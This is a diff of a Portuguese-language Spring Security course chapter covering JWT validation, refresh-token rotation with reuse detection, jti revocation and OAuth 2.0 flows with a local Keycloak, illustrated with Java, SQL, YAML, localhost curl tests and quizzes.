+    authorities.setAuthoritiesClaimName("roles");       // ① nosso claim, não "scope"
+    authorities.setAuthorityPrefix("ROLE_");            // ② USER vira ROLE_USER
+
+    var conversor = new JwtAuthenticationConverter();
+    conversor.setJwtGrantedAuthoritiesConverter(authorities);
+    conversor.setPrincipalClaimName("sub");
+    return conversor;
+}
+```
+
+:::aviso O padrão lê `scope`, com prefixo `SCOPE_`
+Se você emitiu `"roles": ["ADMIN"]` e configurou `hasRole("ADMIN")` sem ajustar o conversor, **toda** requisição recebe 403 — e nada no log diz o motivo de forma óbvia.
+:::
+
+### Validações além da assinatura
+
+```java title="src/main/java/br/com/loja/config/JwtDecoderConfig.java"
+@Bean
+JwtDecoder jwtDecoder(SecretKey chaveJwt, JwtProperties props, UsuarioRepository repo) {
+
+    NimbusJwtDecoder decoder = NimbusJwtDecoder.withSecretKey(chaveJwt)
+        .macAlgorithm(MacAlgorithm.HS256)                      // ① algoritmo FIXO
+        .build();
 
     OAuth2TokenValidator<Jwt> padrao = JwtValidators.createDefaultWithIssuer(props.issuer());
 
-    OAuth2TokenValidator<Jwt> audiencia = jwt -> jwt.getAudience().contains(props.audience())
-        ? OAuth2TokenValidatorResult.success()
-        : OAuth2TokenValidatorResult.failure(new OAuth2Error("invalid_token", "audiência inválida", null));
+    OAuth2TokenValidator<Jwt> audiencia = jwt ->
+        jwt.getAudience().contains(props.audience())
+            ? OAuth2TokenValidatorResult.success()
+            : OAuth2TokenValidatorResult.failure(
+                new OAuth2Error("invalid_token", "audiência inválida", null));
 
     OAuth2TokenValidator<Jwt> versao = jwt -> {
         Integer tv = jwt.getClaim("tv");
         Integer atual = repo.tokenVersionDe(Long.valueOf(jwt.getSubject()));
         return Objects.equals(tv, atual)
             ? OAuth2TokenValidatorResult.success()
-            : OAuth2TokenValidatorResult.failure(new OAuth2Error("invalid_token", "token revogado", null));
+            : OAuth2TokenValidatorResult.failure(
+                new OAuth2Error("invalid_token", "token revogado", null));
     };
 
     decoder.setJwtValidator(new DelegatingOAuth2TokenValidator<>(padrao, audiencia, versao));
@@ -1554,264 +1294,416 @@ JwtDecoder jwtDecoder(JwtProperties props, UsuarioRepository repo) {
 }
 ```
 
-> O validador de versão consulta o banco a cada requisição. Em volume alto, guarde o `tokenVersion` em cache (Fase 5, tópico 14) com TTL curto.
+```anotacao
+5: fixar o algoritmo fecha a porta para a confusão RS256↔HS256 e para `alg: none`.
+8: o validador padrão já confere assinatura, `exp`, `nbf` e `iss`.
+10-14: `aud` evita que um token emitido para outra API seja aceito aqui.
+16-23: a versão do token permite invalidar tudo de um usuário com um único incremento no banco.
+```
 
-#### Lista de bloqueio por `jti` no Redis
+:::dica O validador de versão consulta o banco
+Em volume alto, isso é uma consulta por requisição. Guarde `tokenVersion` em cache (Fase 5, aula 20) com TTL curto, ou aceite a janela de alguns segundos.
+:::
 
-```java
+### Usando o token no controller
+
+```java title="src/main/java/br/com/loja/usuario/EuController.java"
+@GetMapping("/api/eu")
+Map<String, Object> eu(@AuthenticationPrincipal Jwt jwt) {
+    return Map.of(
+        "id", jwt.getSubject(),
+        "email", jwt.getClaimAsString("email"),
+        "papeis", jwt.getClaimAsStringList("roles"),
+        "expiraEm", Objects.requireNonNull(jwt.getExpiresAt()).toString());
+}
+```
+
+### As respostas de erro
+
+```bash title="terminal"
+curl -i localhost:8080/api/eu
+# HTTP/1.1 401
+# WWW-Authenticate: Bearer
+
+curl -i -H "Authorization: Bearer $TOKEN_EXPIRADO" localhost:8080/api/eu
+# HTTP/1.1 401
+# WWW-Authenticate: Bearer error="invalid_token", error_description="Jwt expired at …"
+
+curl -i -H "Authorization: Bearer $TOKEN_USER" localhost:8080/api/admin/usuarios
+# HTTP/1.1 403
+```
+
+### Testando
+
+```java title="src/test/java/br/com/loja/seguranca/ResourceServerTest.java"
+@WebMvcTest(PedidoController.class)
+class ResourceServerTest {
+
+    @Autowired MockMvc mvc;
+
+    @Test
+    void semTokenDa401() throws Exception {
+        mvc.perform(get("/api/pedidos")).andExpect(status().isUnauthorized());
+    }
+
+    @Test
+    void comJwtDeUsuarioComum() throws Exception {
+        mvc.perform(get("/api/pedidos")
+                .with(jwt().jwt(j -> j.subject("42").claim("roles", List.of("USER")))
+                           .authorities(new SimpleGrantedAuthority("ROLE_USER"))))
+           .andExpect(status().isOk());
+    }
+
+    @Test
+    void usuarioComumNaoEntraNoAdmin() throws Exception {
+        mvc.perform(get("/api/admin/usuarios")
+                .with(jwt().authorities(new SimpleGrantedAuthority("ROLE_USER"))))
+           .andExpect(status().isForbidden());
+    }
+
+    @Test
+    void tokenAdulteradoDa401() throws Exception {
+        mvc.perform(get("/api/pedidos").header("Authorization", "Bearer abc.def.ghi"))
+           .andExpect(status().isUnauthorized());
+    }
+}
+```
+
+:::mapa Mapa mental
+`oauth2ResourceServer().jwt()` instala o filtro que lê `Authorization: Bearer`.
+O conversor traduz claims em authorities — e o padrão (`scope`/`SCOPE_`) raramente é o que você emitiu.
+Valide **sempre** assinatura, `exp`, `iss` e `aud`, com o algoritmo fixo.
+Revogação em massa por versão de token; revogação individual por `jti`.
+:::
+
+```quiz
+P: Você emite `"roles": ["ADMIN"]` e usa `hasRole("ADMIN")`, mas recebe 403. Qual é a causa mais provável?
++ O conversor padrão lê o claim `scope` com prefixo `SCOPE_`, e não o seu claim `roles`
+- O token expirou
+- Falta `@EnableMethodSecurity`
+- O algoritmo está errado
+> É preciso ajustar `setAuthoritiesClaimName` e `setAuthorityPrefix`.
+
+P: Por que fixar o algoritmo no decoder?
++ Para impedir ataques que trocam o algoritmo do token, como `alg: none` ou confusão RS256/HS256
+- Para acelerar a validação
+- Porque o Nimbus exige
+- Para reduzir o tamanho do token
+> O atacante controla o header do token; o servidor não pode confiar nele para decidir como validar.
+
+P: Para que serve validar o claim `aud`?
++ Para recusar um token legítimo emitido para **outra** API do mesmo emissor
+- Para identificar o usuário
+- Para medir a expiração
+- Para escolher o algoritmo
+> Sem isso, um token do app mobile valeria no painel administrativo, por exemplo.
+
+P: Qual é a diferença entre revogar por `jti` e por versão de token?
++ `jti` invalida um token específico; a versão invalida todos os tokens daquele usuário de uma vez
+- Não há diferença
+- `jti` só funciona com RS256
+- A versão exige Redis
+> Na prática, usa-se a versão na troca de senha e o `jti` para derrubar uma sessão específica.
+```
+
+---
+
+## 7. Refresh tokens, rotação e revogação
+
+Token de acesso curto protege contra roubo, mas obrigaria login a cada 15 minutos. O refresh token resolve isso — se for implementado com rotação e detecção de reuso.
+
+### Os dois tokens
+
+| | Access token | Refresh token |
+| --- | --- | --- |
+| Vida | Curta (minutos) | Longa (dias) |
+| Enviado para | **Toda** requisição | **Só** o endpoint de renovação |
+| Formato | JWT, validado sem banco | Opaco (aleatório), guardado no banco |
+| Revogação | Difícil | **Fácil**: apaga do banco |
+
+:::fluxo O ciclo
+Login | access + refresh
+API | usa o access
+401 | access expirou
+Refresh | troca por um novo par
+Rotação | o refresh antigo morre
+:::
+
+### A tabela
+
+```sql title="src/main/resources/db/migration/V21__refresh_token.sql"
+create table refresh_token (
+  id         bigint      generated always as identity primary key,
+  usuario_id bigint      not null references usuario(id) on delete cascade,
+  token_hash varchar(64) not null unique,          -- SHA-256; nunca o token em claro
+  familia    uuid        not null,                 -- detecta reuso em cadeia
+  expira_em  timestamptz not null,
+  usado      boolean     not null default false,
+  criado_em  timestamptz not null default now()
+);
+
+create index idx_refresh_familia on refresh_token (familia);
+create index idx_refresh_usuario on refresh_token (usuario_id);
+```
+
+:::definicao Família de tokens
+Todos os refresh tokens descendentes de um mesmo login compartilham um identificador de família. Isso permite, ao detectar reuso, invalidar **toda a linhagem** — e não apenas o token repetido.
+:::
+
+### Gerando com segurança
+
+```java title="src/main/java/br/com/loja/auth/TokenOpaco.java"
+public final class TokenOpaco {
+
+    private static final SecureRandom RANDOM = new SecureRandom();   // ① nunca java.util.Random
+
+    private TokenOpaco() {}
+
+    public static String gerar() {
+        byte[] bytes = new byte[32];                                  // ② 256 bits de entropia
+        RANDOM.nextBytes(bytes);
+        return Base64.getUrlEncoder().withoutPadding().encodeToString(bytes);
+    }
+
+    public static String hash(String token) {
+        try {
+            return HexFormat.of().formatHex(MessageDigest.getInstance("SHA-256")
+                .digest(token.getBytes(StandardCharsets.UTF_8)));     // ③ só o hash vai ao banco
+        } catch (NoSuchAlgorithmException e) {
+            throw new IllegalStateException(e);
+        }
+    }
+}
+```
+
+```anotacao
+3: `java.util.Random` é previsível: dada uma sequência, dá para prever a próxima. SecureRandom, não.
+8: 32 bytes aleatórios tornam a adivinhação inviável.
+13-14: como o token é aleatório e de alta entropia, SHA-256 basta — BCrypt seria desnecessário e lento aqui.
+```
+
+### Emissão do par
+
+```java title="src/main/java/br/com/loja/auth/TokenService.java"
+@Transactional
+public TokenResposta emitirPar(UsuarioAutenticado u, UUID familia) {
+    String access  = emitirAccessToken(u);
+    String refresh = TokenOpaco.gerar();
+
+    refreshRepo.save(new RefreshToken(
+        u.getId(),
+        TokenOpaco.hash(refresh),
+        familia != null ? familia : UUID.randomUUID(),
+        Instant.now().plus(props.refreshTtl())));
+
+    return new TokenResposta(access, refresh, "Bearer", props.accessTtl().toSeconds());
+}
+```
+
+### Renovação com detecção de reuso
+
+```java title="src/main/java/br/com/loja/auth/RefreshService.java"
 @Service
-class RevogacaoService {
+public class RefreshService {
+
+    private static final Logger log = LoggerFactory.getLogger(RefreshService.class);
+
+    private final RefreshTokenRepository repo;
+    private final UsuarioDetailsService usuarios;
+    private final TokenService tokens;
+
+    @Transactional
+    public TokenResposta renovar(String refreshBruto) {
+        RefreshToken token = repo.findByTokenHash(TokenOpaco.hash(refreshBruto))
+            .orElseThrow(() -> new BadCredentialsException("Refresh token inválido"));
+
+        if (token.isUsado()) {                                  // ① já rotacionado: roubo provável
+            repo.revogarFamilia(token.getFamilia());
+            log.warn("reuso de refresh token detectado usuario={} familia={}",
+                     token.getUsuarioId(), token.getFamilia());
+            throw new BadCredentialsException("Sessão encerrada por segurança");
+        }
+        if (token.getExpiraEm().isBefore(Instant.now())) {
+            throw new BadCredentialsException("Refresh token expirado");
+        }
+
+        token.marcarUsado();                                    // ② rotação
+        var u = usuarios.carregarPorId(token.getUsuarioId());
+        return tokens.emitirPar(u, token.getFamilia());         // ③ mesma família
+    }
+}
+```
+
+```java title="src/main/java/br/com/loja/auth/RefreshTokenRepository.java"
+@Modifying
+@Query("update RefreshToken r set r.usado = true where r.familia = :familia")
+int revogarFamilia(@Param("familia") UUID familia);
+
+@Modifying
+@Query("update RefreshToken r set r.usado = true where r.usuarioId = :id")
+int revogarTodosDoUsuario(@Param("id") Long usuarioId);
+```
+
+:::bastidor Por que o reuso indica roubo
+Com rotação, cada refresh token é usado **uma vez**. Se o mesmo token aparece duas vezes, ou o cliente legítimo repetiu uma requisição, ou alguém copiou o token. Como não dá para distinguir, a resposta segura é derrubar a família inteira e obrigar um login novo.
+:::
+
+### Logout
+
+```java title="src/main/java/br/com/loja/auth/AuthController.java"
+@PostMapping("/logout")
+@ResponseStatus(HttpStatus.NO_CONTENT)
+void logout(@RequestBody RefreshRequest req) {
+    refreshService.revogar(req.refreshToken());
+}
+
+@PostMapping("/logout-todos")
+@ResponseStatus(HttpStatus.NO_CONTENT)
+void logoutDeTudo(@AuthenticationPrincipal UsuarioAutenticado u) {
+    refreshService.revogarTodosDoUsuario(u.getId());
+}
+```
+
+### Entregando o refresh em cookie
+
+```java title="src/main/java/br/com/loja/auth/AuthController.java"
+@PostMapping("/login")
+ResponseEntity<AccessResposta> login(@Valid @RequestBody LoginRequest req) {
+    var par = service.autenticar(req);
+
+    ResponseCookie cookie = ResponseCookie.from("refresh", par.refreshToken())
+        .httpOnly(true)                       // ① JavaScript não lê
+        .secure(true)                         // ② só por HTTPS
+        .sameSite("Strict")                   // ③ não vai em requisição de outro site
+        .path("/api/auth/refresh")            // ④ só nessa rota
+        .maxAge(Duration.ofDays(7))
+        .build();
+
+    return ResponseEntity.ok()
+        .header(HttpHeaders.SET_COOKIE, cookie.toString())
+        .body(new AccessResposta(par.accessToken(), "Bearer", par.expiresIn()));
+}
+```
+
+### Revogação individual por `jti`
+
+```java title="src/main/java/br/com/loja/auth/RevogacaoService.java"
+@Service
+public class RevogacaoService {
 
     private final StringRedisTemplate redis;
 
-    void revogar(Jwt jwt) {
-        Duration restante = Duration.between(Instant.now(), jwt.getExpiresAt());
+    public void revogar(Jwt jwt) {
+        Duration restante = Duration.between(Instant.now(), Objects.requireNonNull(jwt.getExpiresAt()));
         if (!restante.isNegative()) {
-            redis.opsForValue().set("jwt:bloqueado:" + jwt.getId(), "1", restante);   // TTL = vida restante
+            redis.opsForValue().set("jwt:bloqueado:" + jwt.getId(), "1", restante);  // TTL = vida restante
         }
     }
 
-    boolean estaRevogado(String jti) {
+    public boolean estaRevogado(String jti) {
         return Boolean.TRUE.equals(redis.hasKey("jwt:bloqueado:" + jti));
     }
 }
 ```
 
-#### Testando o fluxo completo com `curl`
+A lista de bloqueio só precisa guardar o token até a expiração natural — depois disso, ele já não vale.
 
-```bash
-# 1) login
-curl -s -X POST localhost:8080/api/auth/login \
-  -H 'Content-Type: application/json' \
-  -d '{"email":"ana@x.com","senha":"senha-de-teste-123"}' | tee /tmp/t.json
+### Testando o ciclo
 
-ACCESS=$(jq -r .accessToken /tmp/t.json)
-REFRESH=$(jq -r .refreshToken /tmp/t.json)
+```bash title="terminal"
+R1=$(curl -s -X POST localhost:8080/api/auth/login -H 'Content-Type: application/json' \
+     -d '{"email":"ana@x.com","senha":"senha-de-teste-123"}' | jq -r .refreshToken)
 
-# 2) usando o access token
-curl -s -H "Authorization: Bearer $ACCESS" localhost:8080/api/eu
+R2=$(curl -s -X POST localhost:8080/api/auth/refresh -H 'Content-Type: application/json' \
+     -d "{\"refreshToken\":\"$R1\"}" | jq -r .refreshToken)        # ok
 
-# 3) renovando
-curl -s -X POST localhost:8080/api/auth/refresh \
-  -H 'Content-Type: application/json' -d "{\"refreshToken\":\"$REFRESH\"}"
+curl -i -X POST localhost:8080/api/auth/refresh -H 'Content-Type: application/json' \
+     -d "{\"refreshToken\":\"$R1\"}"                                # 401: reuso detectado
 
-# 4) reusando o refresh antigo → deve falhar e derrubar a família inteira
-curl -i -X POST localhost:8080/api/auth/refresh \
-  -H 'Content-Type: application/json' -d "{\"refreshToken\":\"$REFRESH\"}"
+curl -i -X POST localhost:8080/api/auth/refresh -H 'Content-Type: application/json' \
+     -d "{\"refreshToken\":\"$R2\"}"                                # 401 TAMBÉM: família derrubada
 ```
 
-#### Armazenamento no cliente: cookie `HttpOnly` para o refresh
+:::mapa Mapa mental
+Access curto e sem estado; refresh longo, opaco e guardado — como **hash**.
+Rotação a cada uso; reuso derruba a família inteira.
+Trocar a senha revoga tudo (versão de token + refresh tokens).
+Refresh em cookie `HttpOnly` com `path` restrito reduz a superfície.
+:::
 
-```java
-ResponseCookie cookie = ResponseCookie.from("refresh", refreshToken)
-    .httpOnly(true).secure(true).sameSite("Strict")
-    .path("/api/auth/refresh")                 // só vai nessa rota
-    .maxAge(Duration.ofDays(7)).build();
+```quiz
+P: Por que guardar apenas o hash do refresh token no banco?
++ Porque, se o banco vazar, os tokens roubados não podem ser usados
+- Para economizar espaço
+- Porque o token é longo demais para a coluna
+- Porque o Spring exige
+> É o mesmo raciocínio das senhas, com um detalhe: como o token é aleatório e longo, SHA-256 basta.
 
-return ResponseEntity.ok()
-    .header(HttpHeaders.SET_COOKIE, cookie.toString())
-    .body(new TokenResposta(accessToken, "Bearer", 900));   // access fica só em memória no front
+P: O que significa o mesmo refresh token ser apresentado duas vezes?
++ Que ele foi reusado, o que indica cópia: a resposta segura é invalidar toda a família
+- Que o cliente está funcionando corretamente
+- Que a rotação falhou
+- Que o token expirou
+> Não dá para distinguir cliente distraído de atacante, então assume-se o pior.
+
+P: Por que o cookie do refresh usa `path=/api/auth/refresh`?
++ Para o navegador só enviá-lo nessa rota, reduzindo a exposição
+- Para melhorar o desempenho
+- Porque cookies exigem um path
+- Para permitir CORS
+> Um cookie com `path=/` acompanharia todas as requisições, inclusive as que não precisam dele.
+
+P: Até quando um `jti` precisa ficar na lista de bloqueio?
++ Até a expiração natural daquele token
+- Para sempre
+- Por 24 horas
+- Até o próximo login
+> Depois do `exp`, o token já é inválido por conta própria, e a entrada só ocuparia memória.
 ```
 
 ---
 
-### Erros comuns
+## 8. OAuth 2.0: papéis, fluxos e quando usar
 
-- Achar que JWT "criptografa" os dados.
-- Token de acesso com validade de **dias** ou **sem** expiração.
-- Segredo no código-fonte ou no repositório.
-- Colocar o **papel** só no front-end, sem validar no servidor.
-- Confiar em claims **sem** validar a assinatura (decodificar ≠ validar).
-- Usar o mesmo token para tudo (acesso e renovação).
+OAuth 2.0 é um protocolo de **autorização delegada**: deixa uma aplicação acessar recursos em nome do usuário, sem receber a senha dele.
 
-### Exercícios
+:::analogia Analogia — a chave do manobrista
+Você entrega ao manobrista uma chave que só liga o carro e abre a porta, não o porta-malas, e que expira em duas horas. Não é a sua chave: é um **token** com escopo e prazo. OAuth faz isso com acesso a dados.
+:::
 
-1. Emita um JWT no login, cole em [jwt.io](https://jwt.io) e leia os claims. Confirme que o payload é legível.
-2. Proteja `/api/admin/**` com `hasRole("ADMIN")` e teste com tokens de usuário comum e de admin (401 vs 403).
-3. Implemente `refresh` com **rotação** e armazene o refresh token (apenas o **hash** dele) no banco.
-4. Adicione validação de `iss` e `aud` e prove que um token de outro emissor é rejeitado.
-5. Implemente `tokenVersion` e invalide tokens antigos ao trocar a senha.
+:::definicao OAuth não é autenticação
+Ele responde "este aplicativo pode acessar tal recurso?". Saber **quem** é o usuário é papel do OpenID Connect, construído em cima dele (aula 10).
+:::
 
----
-
-## 5. OAuth 2.0
-
-**OAuth 2.0** (RFC 6749) é um protocolo de **autorização delegada**: permite que uma aplicação acesse recursos **em nome do usuário**, **sem receber a senha dele**. É o "Permitir que o aplicativo X acesse seus contatos do Google?".
-
-> OAuth 2.0 é sobre **autorização** (acesso a recursos), **não** sobre autenticação. Saber "quem é o usuário" é o papel do **OpenID Connect** (próximo tópico).
-
-### Os papéis
+### Os quatro papéis
 
 | Papel | Quem é | Exemplo |
 | --- | --- | --- |
 | **Resource Owner** | O dono dos dados | O usuário |
-| **Client** | A aplicação que quer acesso | Seu app web/mobile ou seu back-end |
-| **Authorization Server** | Autentica o usuário e **emite tokens** | Google, Keycloak, Auth0, Spring Authorization Server |
-| **Resource Server** | A API que guarda os dados e valida tokens | Sua API Spring |
+| **Client** | A aplicação que quer acesso | Seu app web, mobile ou back-end |
+| **Authorization Server** | Autentica o usuário e **emite tokens** | Keycloak, Google, Auth0 |
+| **Resource Server** | Guarda os dados e valida tokens | A sua API (aula 6) |
 
-### Conceitos
+### Os fluxos
 
-| Termo | Significado |
-| --- | --- |
-| **Access token** | Credencial de curta duração para chamar a API |
-| **Refresh token** | Obtém novos access tokens |
-| **Scope** | Permissão pedida (`pedidos:ler`, `perfil`) |
-| **Redirect URI** | Para onde o servidor devolve o usuário (deve ser **cadastrado e conferido** exatamente) |
-| **Client ID / Secret** | Identificação do cliente (o secret só em clientes **confidenciais**) |
-
-### Fluxos (*grant types*)
-
-| Fluxo | Quando usar | Observação |
+| Fluxo | Quando usar | Situação |
 | --- | --- | --- |
-| **Authorization Code + PKCE** | Apps web, SPAs e mobile, com **usuário** envolvido | **O padrão atual para tudo que tem usuário** |
-| **Client Credentials** | **Máquina com máquina** (serviço chamando serviço) | Sem usuário |
-| **Refresh Token** | Renovar o access token | Complementa os demais |
-| ~~Implicit~~ | — | **Obsoleto**: tokens expostos na URL |
+| **Authorization Code + PKCE** | App web, SPA e mobile, com usuário | **O padrão atual** |
+| **Client Credentials** | Serviço chamando serviço | Sem usuário |
+| **Refresh Token** | Renovar o access token | Complementar |
+| ~~Implicit~~ | — | **Obsoleto**: token exposto na URL |
 | ~~Password (ROPC)~~ | — | **Obsoleto**: o cliente recebe a senha |
 
-### Authorization Code + PKCE, passo a passo
+### Client Credentials, ponta a ponta
 
-```text
- Usuário/Navegador          Client (seu app)           Authorization Server        Resource Server (API)
-        │                          │                            │                          │
-        │  1. clica "Entrar"       │                            │                          │
-        │─────────────────────────►│                            │                          │
-        │                          │ 2. gera code_verifier (aleatório)                     │
-        │                          │    code_challenge = SHA256(code_verifier)             │
-        │ 3. redireciona ─────────────────────────────────────► │                          │
-        │    /authorize?response_type=code&client_id=…&redirect_uri=…                       │
-        │               &scope=…&state=XYZ&code_challenge=…&code_challenge_method=S256      │
-        │ 4. usuário faz login e consente no servidor de autorização                       │
-        │ ◄─────────── 5. redireciona p/ redirect_uri?code=ABC&state=XYZ                    │
-        │─────────────────────────►│                            │                          │
-        │                          │ 6. POST /token  (code, code_verifier, client_id…)     │
-        │                          │───────────────────────────►│                          │
-        │                          │ ◄── 7. access_token (+ refresh_token, + id_token)     │
-        │                          │ 8. GET /api/recurso  Authorization: Bearer <access>   │
-        │                          │──────────────────────────────────────────────────────►│
-        │                          │ ◄───────────────────────────────────── 9. dados       │
-```
-
-Por que cada peça existe:
-
-- **`code`** passa pelo navegador (visível), mas **sozinho não serve**: precisa ser trocado no canal seguro (passo 6).
-- **`state`** é um valor aleatório que o client confere na volta; **previne CSRF** no fluxo de login.
-- **PKCE** (*Proof Key for Code Exchange*) prova que **quem troca o código é quem o pediu**, mesmo para clientes **públicos** (SPA, mobile) que não podem guardar um segredo. Hoje é recomendado para **todos** os clientes.
-
-### Client Credentials (serviço a serviço)
-
-```text
-Serviço A ──POST /token (grant_type=client_credentials, client_id, client_secret, scope)──► Auth Server
-Serviço A ◄─────────────────────── access_token ────────────────────────────────────────
-Serviço A ──GET /api/recurso  Authorization: Bearer <access_token>──► Serviço B
-```
-
-Não há usuário; o token representa o **próprio serviço**.
-
-### Spring: sua API como Resource Server
-
-A mesma configuração do JWT, mas agora o decoder aponta para o **servidor de autorização** (ele publica as chaves públicas em um endpoint JWKS):
-
-```yaml
-spring:
-  security:
-    oauth2:
-      resourceserver:
-        jwt:
-          issuer-uri: https://auth.minhaempresa.com/realms/principal   # descoberta automática
-          # ou: jwk-set-uri: https://auth.exemplo.com/.well-known/jwks.json
-```
-
-```java
-http.authorizeHttpRequests(a -> a
-        .requestMatchers(HttpMethod.GET, "/api/pedidos/**").hasAuthority("SCOPE_pedidos:ler")
-        .requestMatchers(HttpMethod.POST, "/api/pedidos/**").hasAuthority("SCOPE_pedidos:escrever")
-        .anyRequest().authenticated())
-    .oauth2ResourceServer(o -> o.jwt(Customizer.withDefaults()));
-```
-
-Com `issuer-uri`, o Spring baixa as chaves e valida assinatura, `iss` e `exp` sem você escrever um decoder. Os **scopes** do token viram authorities `SCOPE_*`.
-
-### Spring: sua aplicação como *Client* (login social)
-
-```yaml
-spring:
-  security:
-    oauth2:
-      client:
-        registration:
-          github:
-            client-id: ${GITHUB_CLIENT_ID}
-            client-secret: ${GITHUB_CLIENT_SECRET}
-            scope: read:user, user:email
-```
-
-```java
-http.authorizeHttpRequests(a -> a.anyRequest().authenticated())
-    .oauth2Login(Customizer.withDefaults());
-```
-
-O Spring gera sozinho `/oauth2/authorization/github`, trata o *callback*, troca o `code` e cria a sessão. Para chamar **outra API** em nome do usuário, use `OAuth2AuthorizedClientManager` / o `RestClient` com interceptor OAuth2.
-
-### Emitindo tokens você mesmo?
-
-Você pode **ser** o servidor de autorização. O **Spring Authorization Server** (incorporado ao Spring Security 7; confira) implementa OAuth 2.1/OIDC. Mas **operar um servidor de autorização é difícil**; muitas equipes usam **Keycloak**, Auth0, Okta, Cognito ou Entra ID e deixam a API como *Resource Server*. Regra prática: **não reinvente identidade** se um produto maduro resolve.
-
-### Boas práticas
-
-- Use **Authorization Code + PKCE** (descarte *Implicit* e *Password*).
-- **Redirect URI exata**, sem curingas.
-- **Scopes mínimos** (princípio do menor privilégio).
-- Valide **`iss`**, **`aud`**, `exp` e o **scope** na API.
-- Guarde **client secrets** em cofre, nunca no front-end.
-- Tokens de acesso curtos; refresh com rotação.
-
-### Mais exemplos na prática
-
-#### Keycloak local para estudar
-
-```yaml
-services:
-  keycloak:
-    image: quay.io/keycloak/keycloak:latest
-    command: ["start-dev", "--http-port=8081"]
-    environment:
-      KC_BOOTSTRAP_ADMIN_USERNAME: admin
-      KC_BOOTSTRAP_ADMIN_PASSWORD: admin
-    ports: ["8081:8081"]
-```
-
-```bash
-# 1) criar realm "loja", 2) criar client "loja-api" (bearer-only) e "loja-web" (public, PKCE)
-# 3) criar usuário e senha, 4) conferir os endpoints:
-curl -s http://localhost:8081/realms/loja/.well-known/openid-configuration | jq '.authorization_endpoint, .token_endpoint, .jwks_uri'
-```
-
-#### Client credentials, ponta a ponta
-
-```bash
+```bash title="terminal"
 curl -s -X POST http://localhost:8081/realms/loja/protocol/openid-connect/token \
   -d grant_type=client_credentials \
   -d client_id=servico-relatorios \
-  -d client_secret=$SEGREDO | jq -r .access_token
+  -d client_secret=$RELATORIOS_SECRET | jq -r .access_token
 ```
 
-```java
-// no Spring, o lado cliente faz isso sozinho
-@Bean
-OAuth2AuthorizedClientManager clientManager(ClientRegistrationRepository registros,
-                                            OAuth2AuthorizedClientService servico) {
-    var provider = OAuth2AuthorizedClientProviderBuilder.builder()
-        .clientCredentials()
-        .refreshToken()
-        .build();
-    var manager = new AuthorizedClientServiceOAuth2AuthorizedClientManager(registros, servico);
-    manager.setAuthorizedClientProvider(provider);
-    return manager;
-}
-```
-
-```yaml
+```yaml title="src/main/resources/application.yml"
 spring:
   security:
     oauth2:
@@ -1827,40 +1719,200 @@ spring:
             token-uri: http://localhost:8081/realms/loja/protocol/openid-connect/token
 ```
 
-```java
+```java title="src/main/java/br/com/loja/config/ClientCredentialsConfig.java"
 @Bean
-RestClient relatoriosClient(RestClient.Builder builder, OAuth2AuthorizedClientManager manager) {
-    var interceptor = new OAuth2ClientHttpRequestInterceptor(manager);   // nome varia por versão
-    return builder.baseUrl("https://relatorios.interno").requestInterceptor(interceptor).build();
+OAuth2AuthorizedClientManager clientManager(ClientRegistrationRepository registros,
+                                            OAuth2AuthorizedClientService servico) {
+    var provider = OAuth2AuthorizedClientProviderBuilder.builder()
+        .clientCredentials()
+        .refreshToken()
+        .build();
+
+    var manager = new AuthorizedClientServiceOAuth2AuthorizedClientManager(registros, servico);
+    manager.setAuthorizedClientProvider(provider);
+    return manager;
 }
 ```
 
-#### PKCE na mão (para entender o que a biblioteca faz)
+O Spring obtém, guarda e renova o token sozinho. O seu código só faz a chamada HTTP.
 
-```java
+### Scopes na API
+
+```yaml title="src/main/resources/application.yml"
+spring:
+  security:
+    oauth2:
+      resourceserver:
+        jwt:
+          issuer-uri: http://localhost:8081/realms/loja      # descoberta automática + JWKS
+```
+
+```java title="src/main/java/br/com/loja/config/SecurityConfig.java"
+http.authorizeHttpRequests(a -> a
+        .requestMatchers(HttpMethod.GET,    "/api/pedidos/**").hasAuthority("SCOPE_pedidos:ler")
+        .requestMatchers(HttpMethod.POST,   "/api/pedidos/**").hasAuthority("SCOPE_pedidos:escrever")
+        .requestMatchers(HttpMethod.DELETE, "/api/pedidos/**").hasAuthority("SCOPE_pedidos:admin")
+        .anyRequest().authenticated())
+    .oauth2ResourceServer(o -> o.jwt(Customizer.withDefaults()));
+```
+
+:::dica `issuer-uri` faz muito trabalho
+Com ele, o Spring baixa `/.well-known/openid-configuration`, descobre o endereço do JWKS, busca as chaves públicas e passa a validar assinatura, `iss` e `exp` sem você escrever um decoder.
+:::
+
+### Keycloak local, para praticar
+
+```yaml title="docker-compose.yml"
+services:
+  keycloak:
+    image: quay.io/keycloak/keycloak:latest
+    command: ["start-dev", "--http-port=8081"]
+    environment:
+      KC_BOOTSTRAP_ADMIN_USERNAME: admin
+      KC_BOOTSTRAP_ADMIN_PASSWORD: admin
+    ports: ["8081:8081"]
+```
+
+```bash title="terminal"
+curl -s http://localhost:8081/realms/loja/.well-known/openid-configuration \
+  | jq '.authorization_endpoint, .token_endpoint, .jwks_uri'
+```
+
+### Mapeando papéis do Keycloak
+
+```java title="src/main/java/br/com/loja/config/KeycloakConversor.java"
+@Bean
+JwtAuthenticationConverter keycloakConverter() {
+    var conversor = new JwtAuthenticationConverter();
+    conversor.setJwtGrantedAuthoritiesConverter(jwt -> {
+        Collection<GrantedAuthority> escopos =
+            new JwtGrantedAuthoritiesConverter().convert(jwt);          // SCOPE_*
+
+        Map<String, Object> realm = jwt.getClaim("realm_access");
+        @SuppressWarnings("unchecked")
+        List<String> roles = realm == null
+            ? List.of()
+            : (List<String>) realm.getOrDefault("roles", List.of());
+
+        var todas = new ArrayList<GrantedAuthority>(Objects.requireNonNull(escopos));
+        roles.forEach(r -> todas.add(new SimpleGrantedAuthority("ROLE_" + r.toUpperCase())));
+        return todas;
+    });
+    return conversor;
+}
+```
+
+### Emitir tokens você mesmo?
+
+Você **pode**: o Spring Authorization Server implementa OAuth 2.1 e OIDC. Mas operar um servidor de autorização envolve rotação de chaves, consentimento, registro de clientes, revogação e conformidade.
+
+:::aviso Não reinvente identidade
+Se um produto maduro (Keycloak, Auth0, Okta, Cognito, Entra ID) resolve, use-o e deixe a sua API como *Resource Server*. Escreva o seu próprio login local (aulas 2 a 7) quando o escopo for um sistema só.
+:::
+
+:::mapa Mapa mental
+Quatro papéis: dono, cliente, servidor de autorização, servidor de recursos.
+Com usuário: **Authorization Code + PKCE**. Sem usuário: **Client Credentials**.
+*Implicit* e *Password* estão obsoletos.
+`issuer-uri` entrega descoberta e JWKS de graça.
+Scopes são permissões do **token**; papéis são permissões do **usuário** — e os dois convivem.
+:::
+
+```quiz
+P: OAuth 2.0 resolve autenticação?
++ Não: ele trata de autorização delegada; identidade é papel do OpenID Connect
